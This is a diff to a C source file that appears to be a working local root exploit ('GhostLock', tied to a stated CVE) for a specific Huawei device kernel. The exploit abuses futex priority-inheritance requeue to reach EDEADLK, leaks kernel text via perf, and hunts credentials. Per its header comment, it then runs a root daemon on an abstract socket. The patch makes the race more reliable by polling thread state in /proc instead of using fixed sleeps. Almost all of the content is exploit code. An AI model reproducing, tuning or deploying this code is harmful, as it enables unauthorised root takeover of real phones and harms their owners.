@@ -1,8 +1,7 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
- * Patches applied: sample_syscall 4th arg, capget v3 buffer,
- * setfsuid/setfsgid, re-exec as root daemon on abstract socket "@ghostd",
- * increased futex PI settle delays for Shizuku/scheduler stability.
+ * Includes /proc task-state polling before FUTEX_CMP_REQUEUE_PI to ensure
+ * waiter is queued in futex_wait_requeue_pi before triggering EDEADLK.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -61,7 +60,7 @@ static volatile int o_ready=0, w_ready=0, o_blocking=0, w_waiting=0;
 static volatile int edeadlk_done=0, pselect_ready=0;
 static volatile int walk1_done=0, cred_found=0;
 static volatile uint64_t cred_addr=0;
-static pid_t w_tid=0;
+static pid_t w_tid=0, o_tid=0;
 
 static void pr(const char *fmt,...){
     char b[512]; va_list ap; va_start(ap,fmt);
@@ -72,6 +71,27 @@ static long xfutex(uint32_t *u,int op,uint32_t val,void *ts,uint32_t *u2,uint32_
     return syscall(SYS_futex,u,op,val,ts,u2,v3);
 }
 static void fdset_put(fd_set *s,int w,uint64_t v){ memcpy((char*)s+w*8,&v,8); }
+
+/* Poll /proc/self/task/<tid>/stat until state is S (sleeping) or D */
+static int wait_thread_blocked(pid_t tid, int timeout_ms) {
+    char path[128], buf[256];
+    snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
+    int loops = timeout_ms / 5;
+    for (int i = 0; i < loops; i++) {
+        int fd = open(path, O_RDONLY);
+        if (fd >= 0) {
+            ssize_t n = read(fd, buf, sizeof(buf) - 1);
+            close(fd);
+            if (n > 0) {
+                buf[n] = 0;
+                char *rp = strrchr(buf, ')');
+                if (rp && rp[1] == ' ' && (rp[2] == 'S' || rp[2] == 'D')) return 0;
+            }
+        }
+        usleep(5000);
+    }
+    return -1;
+}
 
 static int leak_text(void){
     struct perf_event_attr pe={0};
@@ -292,7 +312,7 @@ static void *helper_fn(void *arg){
     return NULL;
 }
 
-static void *owner_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid);
+static void *owner_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid); o_tid=t;
     setpriority(PRIO_PROCESS,0,19);
     __atomic_store_n(&futex2,(uint32_t)t,__ATOMIC_RELEASE);
     __atomic_store_n(&o_ready,1,__ATOMIC_RELEASE);
@@ -306,7 +326,7 @@ static void *waiter_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid); w_
     __atomic_store_n(&cycle_futex,(uint32_t)t,__ATOMIC_RELEASE);
     __atomic_store_n(&w_ready,1,__ATOMIC_RELEASE);
     while(!__atomic_load_n(&o_blocking,__ATOMIC_ACQUIRE)) sched_yield();
-    usleep(60000);
+    usleep(20000);
     __atomic_store_n(&w_waiting,1,__ATOMIC_RELEASE);
     struct timespec ts; clock_gettime(CLOCK_MONOTONIC,&ts);
     ts.tv_nsec+=500000000; if(ts.tv_nsec>=1000000000){ts.tv_sec++;ts.tv_nsec-=1000000000;}
@@ -392,7 +412,12 @@ int main(int argc, char **argv){
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
-    usleep(150000); setpriority(PRIO_PROCESS,w_tid,15);
+    if (wait_thread_blocked(w_tid, 1500) < 0) {
+        pr("[!] waiter did not block in time\n");
+        return 1;
+    }
+    setpriority(PRIO_PROCESS,w_tid,15);
+    usleep(30000);
 
     long ret=xfutex(&futex1,FCRQ,1,(void*)(uintptr_t)1,&futex2,0);
     if(ret!=-1||errno!=EDEADLK){pr("[!] no EDEADLK\n");return 1;}
